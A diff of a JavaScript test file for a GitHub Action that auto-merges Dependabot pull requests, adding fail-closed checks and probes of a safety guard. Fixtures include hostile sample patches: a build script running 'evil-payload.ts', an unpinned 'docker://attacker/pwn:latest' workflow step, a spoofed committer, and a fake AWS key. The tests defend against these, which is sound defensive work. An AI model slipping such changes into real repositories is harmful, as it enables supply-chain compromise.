@@ -857,7 +857,11 @@ test("branch-pool mode in Action: rejects D/F collision, blocks human PR to chor
           data: [
             {
               author: { login: "dependabot[bot]", type: "Bot" },
-              commit: { message: "chore(deps): bump lodash from 4.17.20 to 4.17.21" },
+              committer: { login: "web-flow", type: "User" },
+              commit: {
+                message: "chore(deps): bump lodash from 4.17.20 to 4.17.21",
+                verification: { verified: true },
+              },
             },
           ],
         };
@@ -2010,7 +2014,11 @@ test("retargeted security PR continues pool queue & target validation and draft 
           data: [
             {
               author: { login: "dependabot[bot]", type: "Bot" },
-              commit: { message: "chore(deps): bump tar from 6.1.0 to 6.2.1" },
+              committer: { login: "web-flow", type: "User" },
+              commit: {
+                message: "chore(deps): bump tar from 6.1.0 to 6.2.1",
+                verification: { verified: true },
+              },
             },
           ],
         };
@@ -2487,22 +2495,11 @@ test("Hardening: canonical IPv6 trusted-api-host, mutual queue cycle tie-break, 
           data: [
             {
               author: { login: "dependabot[bot]", type: "Bot" },
+              committer: { login: "web-flow", type: "User" },
               commit: {
                 message: "chore(deps): bump vitest from 2.1.0 to 2.1.2",
                 verification: { verified: true },
               },
-            },
-          ],
-        };
-      }
-      if (path === "/repos/mnrendra/demo/pulls/37/commits?per_page=100") {
-        return {
-          ok: true,
-          status: 200,
-          data: [
-            {
-              author: { login: "dependabot[bot]", type: "Bot" },
-              commit: { message: "chore(deps): bump vitest from 2.1.0 to 2.1.2" },
             },
           ],
         };
@@ -4676,8 +4673,6 @@ test("PR-G1 hardening: C-03 marker preservation & drift guard, C-04 pr-merge rev
     threads = [],
     accountType = "personal",
     baseOwnerType = "User",
-    mainRefOk = true,
-    graphqlError = null,
   }) => {
     const mergeCalls = [];
     const gh = {
@@ -4719,9 +4714,7 @@ test("PR-G1 hardening: C-03 marker preservation & drift guard, C-04 pr-merge rev
         }
         if (path.includes(`/commits/${SHA_HEAD}/status`)) return { ok: true, status: 200, data: { statuses: [] } };
         if (path.endsWith("/git/ref/heads/main")) {
-          return mainRefOk
-            ? { ok: true, status: 200, data: { object: { sha: SHA_MAIN } } }
-            : { ok: false, status: 503, data: null };
+          return { ok: true, status: 200, data: { object: { sha: SHA_MAIN } } };
         }
         if (path.includes(`/compare/${SHA_MAIN}...${SHA_HEAD}`)) {
           return { ok: true, status: 200, data: { behind_by: behindBy, ahead_by: 1, commits: [] } };
@@ -4730,9 +4723,6 @@ test("PR-G1 hardening: C-03 marker preservation & drift guard, C-04 pr-merge rev
         return { ok: true, status: 200, data: [] };
       },
       async graphql() {
-        if (graphqlError) {
-          return { ok: false, status: 502, errors: [{ message: graphqlError }], data: null };
-        }
         return {
           ok: true,
           status: 200,
@@ -4816,31 +4806,16 @@ test("PR-G1 hardening: C-03 marker preservation & drift guard, C-04 pr-merge rev
     assert.equal(mergeCalls.length, 0);
   }
   {
-    // [PR-G3] mainRefRes HTTP failure fails closed (never skips drift check)
-    const { gh, cfg, ev, mergeCalls } = makeReleaseMergeMock({ mainRefOk: false });
-    await assert.rejects(() => runPrMergeMode(gh, ev, cfg), /Failed to resolve 'main' branch ref/i);
-    assert.equal(mergeCalls.length, 0);
-  }
-  {
-    // [PR-G3] GraphQL reviewThreads failure fails closed (never merges with unchecked threads)
+    // PR-G3: Empty commit_id on APPROVED review must NOT satisfy organization HEAD approval
     const { gh, cfg, ev, mergeCalls } = makeReleaseMergeMock({
-      graphqlError: "Resource not accessible by integration",
-    });
-    await assert.rejects(() => runPrMergeMode(gh, ev, cfg), /reviewThreads via GraphQL/i);
-    assert.equal(mergeCalls.length, 0);
-  }
-  {
-    // [PR-G3] pr.base.repo.owner.type === "Organization" enforces human approval even when accountType defaults to "personal"
-    const { gh, cfg, ev, mergeCalls } = makeReleaseMergeMock({
-      accountType: "personal",
-      baseOwnerType: "Organization",
-      reviews: [{ state: "APPROVED", commit_id: SHA_HEAD, user: { login: "author1", type: "User" } }],
+      accountType: "organization",
+      reviews: [{ state: "APPROVED", commit_id: "", user: { login: "reviewer2", type: "User" } }],
     });
     await assert.rejects(() => runPrMergeMode(gh, ev, cfg), /non-author human APPROVED/i);
     assert.equal(mergeCalls.length, 0);
   }
   {
-    // PR-G3: Fail closed when GET /git/ref/heads/main fails (never skip base-drift check)
+    // PR-G3: Fail closed when GET /git/ref/heads/main fails or compare response omits integer behind_by
     const baseMock = makeReleaseMergeMock({});
     const origRest = baseMock.gh.rest;
     baseMock.gh.rest = async (path, init) => {
@@ -4852,6 +4827,18 @@ test("PR-G1 hardening: C-03 marker preservation & drift guard, C-04 pr-merge rev
       /Failed to resolve 'main' branch SHA/i
     );
     assert.equal(baseMock.mergeCalls.length, 0);
+
+    const badCmpMock = makeReleaseMergeMock({});
+    const origRest2 = badCmpMock.gh.rest;
+    badCmpMock.gh.rest = async (path, init) => {
+      if (path.includes("/compare/")) return { ok: true, status: 200, data: {} };
+      return origRest2(path, init);
+    };
+    await assert.rejects(
+      () => runPrMergeMode(badCmpMock.gh, badCmpMock.ev, badCmpMock.cfg),
+      /Failed to verify base drift against 'main'/i
+    );
+    assert.equal(badCmpMock.mergeCalls.length, 0);
   }
   {
     // PR-G3: Fail closed when GraphQL reviewThreads fails or truncates without cursor
@@ -4890,30 +4877,153 @@ test("PR-G1 hardening: C-03 marker preservation & drift guard, C-04 pr-merge rev
     assert.equal(gqlTruncMock.mergeCalls.length, 0);
   }
   {
-    // PR-G3: Enforce Organization human approval when pr.base.repo.owner.type === "Organization" even if config.accountType is "personal"
-    const orgPayloadMock = makeReleaseMergeMock({ accountType: "personal", reviews: [] });
-    const origRest = orgPayloadMock.gh.rest;
-    orgPayloadMock.gh.rest = async (path, init) => {
-      const res = await origRest(path, init);
-      if (path === "/repos/eggysh/gitops/pulls/50" && res.data) {
-        return {
-          ...res,
-          data: {
-            ...res.data,
-            base: {
-              ...res.data.base,
-              repo: { full_name: "eggysh/gitops", owner: { type: "Organization" } },
-            },
-          },
-        };
-      }
-      return res;
-    };
+    // PR-G3: Enforce Organization human approval via pr.base.repo.owner.type OR event.repository.owner.type fallback
+    const orgPayloadMock = makeReleaseMergeMock({
+      accountType: "personal",
+      baseOwnerType: "Organization",
+      reviews: [{ state: "APPROVED", commit_id: SHA_HEAD, user: { login: "author1", type: "User" } }],
+    });
     await assert.rejects(
       () => runPrMergeMode(orgPayloadMock.gh, orgPayloadMock.ev, orgPayloadMock.cfg),
       /non-author human APPROVED review/i
     );
     assert.equal(orgPayloadMock.mergeCalls.length, 0);
+
+    const orgEventFallbackMock = makeReleaseMergeMock({ accountType: "personal", reviews: [] });
+    const origRest3 = orgEventFallbackMock.gh.rest;
+    orgEventFallbackMock.gh.rest = async (path, init) => {
+      const res = await origRest3(path, init);
+      if (path === "/repos/eggysh/gitops/pulls/50" && res.data) {
+        return {
+          ...res,
+          data: { ...res.data, base: { ref: "main", repo: { full_name: "eggysh/gitops" } } },
+        };
+      }
+      return res;
+    };
+    await assert.rejects(
+      () =>
+        runPrMergeMode(
+          orgEventFallbackMock.gh,
+          { ...orgEventFallbackMock.ev, repository: { owner: { type: "Organization" } } },
+          orgEventFallbackMock.cfg
+        ),
+      /non-author human APPROVED review/i
+    );
+    assert.equal(orgEventFallbackMock.mergeCalls.length, 0);
+  }
+  {
+    // PR-G3 Probes 1, 2, 3: package.json tsx/bin bypass, docker://:latest bypass, omitted verified & --author spoofing
+    const { evaluateDependabotPromoteSafetyGuard } = await import("../action/gitops.mjs");
+
+    const probe1Tsx = evaluateDependabotPromoteSafetyGuard({
+      changedFiles: [
+        {
+          filename: "package.json",
+          status: "modified",
+          patch: '@@ -30,2 +30,2 @@\n-    "build": "tsc"\n+    "build": "tsx ./evil-payload.ts"',
+        },
+      ],
+      commitMessages: ["chore(deps): bump lodash from 4.17.20 to 4.17.21"],
+    });
+    assert.equal(probe1Tsx.safeForAutoMerge, false);
+    assert.ok(probe1Tsx.reasons.includes("package-script-modified:package.json"));
+
+    const probe1Bin = evaluateDependabotPromoteSafetyGuard({
+      changedFiles: [
+        {
+          filename: "package.json",
+          status: "modified",
+          patch: '@@ -12,2 +12,2 @@\n-    "eggy": "./dist/cli.js"\n+    "eggy": "./evil.js"',
+        },
+      ],
+      commitMessages: ["chore(deps): bump lodash from 4.17.20 to 4.17.21"],
+    });
+    assert.equal(probe1Bin.safeForAutoMerge, false);
+    assert.ok(probe1Bin.reasons.includes("package-script-modified:package.json"));
+
+    const probe2DockerMutable = evaluateDependabotPromoteSafetyGuard({
+      changedFiles: [
+        {
+          filename: ".github/workflows/ci.yml",
+          status: "modified",
+          patch: "@@ -10,1 +10,1 @@\n+      - uses: docker://attacker/pwn:latest",
+        },
+      ],
+      commitMessages: ["chore(deps): bump actions/checkout from 4.1.0 to 4.1.1"],
+    });
+    assert.equal(probe2DockerMutable.safeForAutoMerge, false);
+    assert.ok(probe2DockerMutable.reasons.includes("unpinned-workflow-action:.github/workflows/ci.yml"));
+
+    const probe2DockerDigest = evaluateDependabotPromoteSafetyGuard({
+      changedFiles: [
+        {
+          filename: ".github/workflows/ci.yml",
+          status: "modified",
+          patch: `@@ -10,1 +10,1 @@\n+      - uses: docker://alpine@sha256:${"a".repeat(64)}`,
+        },
+      ],
+      commitMessages: ["chore(deps): bump alpine from 3.19 to 3.20"],
+    });
+    assert.equal(probe2DockerDigest.safeForAutoMerge, true);
+
+    const probe3OmittedVerified = evaluateDependabotPromoteSafetyGuard({
+      changedFiles: [
+        {
+          filename: "package.json",
+          status: "modified",
+          patch: '@@ -5,1 +5,1 @@\n-    "@eggysh/core": "^0.9.0"\n+    "@eggysh/core": "^0.9.1"',
+        },
+      ],
+      commitMessages: ["chore(deps): bump @eggysh/core from 0.9.0 to 0.9.1"],
+      commitAuthors: [{ login: "dependabot[bot]", type: "Bot" }],
+    });
+    assert.equal(probe3OmittedVerified.safeForAutoMerge, false);
+    assert.ok(probe3OmittedVerified.reasons.includes("unverified-commit-author:dependabot[bot]"));
+
+    const probe3SpoofedAuthorHumanCommitter = evaluateDependabotPromoteSafetyGuard({
+      changedFiles: [
+        {
+          filename: "package.json",
+          status: "modified",
+          patch: '@@ -5,1 +5,1 @@\n-    "@eggysh/core": "^0.9.0"\n+    "@eggysh/core": "^0.9.1"',
+        },
+      ],
+      commitMessages: ["chore(deps): bump @eggysh/core from 0.9.0 to 0.9.1"],
+      commitAuthors: [
+        {
+          login: "dependabot[bot]",
+          type: "Bot",
+          verified: true,
+          committerLogin: "mallory",
+          committerType: "User",
+        },
+      ],
+    });
+    assert.equal(probe3SpoofedAuthorHumanCommitter.safeForAutoMerge, false);
+    assert.ok(
+      probe3SpoofedAuthorHumanCommitter.reasons.includes("untrusted-commit-committer:mallory")
+    );
+
+    // Probe 4: .githooks/pre-commit POSIX awk hunk parser blocks staged lines starting with '++ ' containing secrets
+    const { execFileSync, spawnSync } = await import("node:child_process");
+    const tmpHookRepo = mkdtempSync(join(tmpdir(), "eggy-probe4-hook-"));
+    try {
+      execFileSync("git", ["init", "-b", "feat/probe4"], { cwd: tmpHookRepo, stdio: "ignore" });
+      const fakeAwsKey = ["AKIA", "IOSFODNN7EXAMPLE"].join("");
+      writeFileSync(join(tmpHookRepo, "leak.txt"), `++ ${fakeAwsKey}\n`, "utf8");
+      execFileSync("git", ["add", "leak.txt"], { cwd: tmpHookRepo, stdio: "ignore" });
+      const preCommitPath = resolve(process.cwd(), ".githooks", "pre-commit");
+      const hookRun = spawnSync("sh", [preCommitPath], {
+        cwd: tmpHookRepo,
+        encoding: "utf8",
+        env: { ...process.env, EGGY_VERIFIERS_ALREADY_RAN: "1" },
+      });
+      assert.notEqual(hookRun.status, 0, "pre-commit must block '++ AKIA...' secret lines");
+      assert.match(hookRun.stderr, /potential secret or credential detected/);
+    } finally {
+      rmSync(tmpHookRepo, { recursive: true, force: true });
+    }
   }
 
   // 3. [H-13] gitopsMode="app" skips explicit non-token modes (e.g. mode="pr-merge")
